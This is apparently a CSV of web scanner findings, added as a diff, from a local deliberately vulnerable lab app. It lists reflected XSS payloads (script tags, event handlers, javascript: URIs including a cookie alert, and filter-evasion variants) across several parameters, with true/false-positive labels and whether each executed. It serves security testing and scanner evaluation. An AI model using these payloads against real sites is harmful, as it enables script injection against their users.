@@ -1,0 +1,139 @@
+﻿Alert Name,Risk,Classification,Score,Method,URL,Parameter,Payload,Executed
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,<script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,<img src=x onerror=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,<svg onload=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,<body onload=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,<iframe src=javascript:alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,"""><script>alert(1)</script>",False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,'><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,""" onmouseover=alert(1) x=""",False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,' onmouseover=alert(1) x=',False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,"""><img src=x onerror=alert(1)>",False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,</textarea><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,</title><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,</style><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,<svg/onload=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,<details open ontoggle=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,<marquee onstart=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,javascript:alert(1),False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,javascript:alert(document.cookie),False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,<ScRiPt>alert(1)</sCriPt>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,<script>alert&#40;1&#41;</script>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,<img src=x onerror=&#97;lert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,"""><svg><script>alert(1)</script></svg>",False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest,username,"'""><img src=x onerror=alert(1)>",True
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,<script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,<img src=x onerror=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,<svg onload=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,<body onload=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,<iframe src=javascript:alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,"""><script>alert(1)</script>",False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,'><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,""" onmouseover=alert(1) x=""",False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,' onmouseover=alert(1) x=',False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,"""><img src=x onerror=alert(1)>",False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,</textarea><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,</title><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,</style><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,<svg/onload=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,<details open ontoggle=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,<marquee onstart=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,javascript:alert(1),False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,javascript:alert(document.cookie),False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,<ScRiPt>alert(1)</sCriPt>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,<script>alert&#40;1&#41;</script>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,<img src=x onerror=&#97;lert(1)>,False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,"""><svg><script>alert(1)</script></svg>",False
+Cross Site Scripting (Reflected),High,TP,61,GET,http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest,id,"'""><img src=x onerror=alert(1)>",True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,<script>alert(1)</script>,True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,<img src=x onerror=alert(1)>,True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,<svg onload=alert(1)>,True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,<body onload=alert(1)>,True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,<iframe src=javascript:alert(1)>,True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,"""><script>alert(1)</script>",True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,'><script>alert(1)</script>,True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,""" onmouseover=alert(1) x=""",False
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,' onmouseover=alert(1) x=',False
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,"""><img src=x onerror=alert(1)>",True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,</textarea><script>alert(1)</script>,True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,</title><script>alert(1)</script>,True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,</style><script>alert(1)</script>,True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,<svg/onload=alert(1)>,True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,<details open ontoggle=alert(1)>,True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,<marquee onstart=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,javascript:alert(1),False
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,javascript:alert(document.cookie),False
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,<ScRiPt>alert(1)</sCriPt>,True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,<script>alert&#40;1&#41;</script>,False
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,<img src=x onerror=&#97;lert(1)>,True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,"""><svg><script>alert(1)</script></svg>",True
+Cross Site Scripting (Reflected),High,TP,83,GET,http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E,name,"'""><img src=x onerror=alert(1)>",True
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,<script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,<img src=x onerror=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,<svg onload=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,<body onload=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,<iframe src=javascript:alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,"""><script>alert(1)</script>",False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,'><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,""" onmouseover=alert(1) x=""",False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,' onmouseover=alert(1) x=',False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,"""><img src=x onerror=alert(1)>",False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,</textarea><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,</title><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,</style><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,<svg/onload=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,<details open ontoggle=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,<marquee onstart=alert(1)>,False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,javascript:alert(1),False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,javascript:alert(document.cookie),False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,<ScRiPt>alert(1)</sCriPt>,False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,<script>alert&#40;1&#41;</script>,False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,<img src=x onerror=&#97;lert(1)>,False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,"""><svg><script>alert(1)</script></svg>",False
+Cross Site Scripting (Reflected),High,TP,45,POST,http://127.0.0.1:4280/vulnerabilities/csp/,include,"'""><img src=x onerror=alert(1)>",False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,<script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,<img src=x onerror=alert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,<svg onload=alert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,<body onload=alert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,<iframe src=javascript:alert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,"""><script>alert(1)</script>",False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,'><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,""" onmouseover=alert(1) x=""",False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,' onmouseover=alert(1) x=',False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,"""><img src=x onerror=alert(1)>",False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,</textarea><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,</title><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,</style><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,<svg/onload=alert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,<details open ontoggle=alert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,<marquee onstart=alert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,javascript:alert(1),False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,javascript:alert(document.cookie),False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,<ScRiPt>alert(1)</sCriPt>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,<script>alert&#40;1&#41;</script>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,<img src=x onerror=&#97;lert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,"""><svg><script>alert(1)</script></svg>",False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,mtxMessage,"'""><img src=x onerror=alert(1)>",False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,<script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,<img src=x onerror=alert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,<svg onload=alert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,<body onload=alert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,<iframe src=javascript:alert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,"""><script>alert(1)</script>",False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,'><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,""" onmouseover=alert(1) x=""",False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,' onmouseover=alert(1) x=',False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,"""><img src=x onerror=alert(1)>",False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,</textarea><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,</title><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,</style><script>alert(1)</script>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,<svg/onload=alert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,<details open ontoggle=alert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,<marquee onstart=alert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,javascript:alert(1),False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,javascript:alert(document.cookie),False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,<ScRiPt>alert(1)</sCriPt>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,<script>alert&#40;1&#41;</script>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,<img src=x onerror=&#97;lert(1)>,False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,"""><svg><script>alert(1)</script></svg>",False
+Cross Site Scripting (Reflected),High,FP,100,POST,http://127.0.0.1:4280/vulnerabilities/xss_s/,txtName,"'""><img src=x onerror=alert(1)>",False
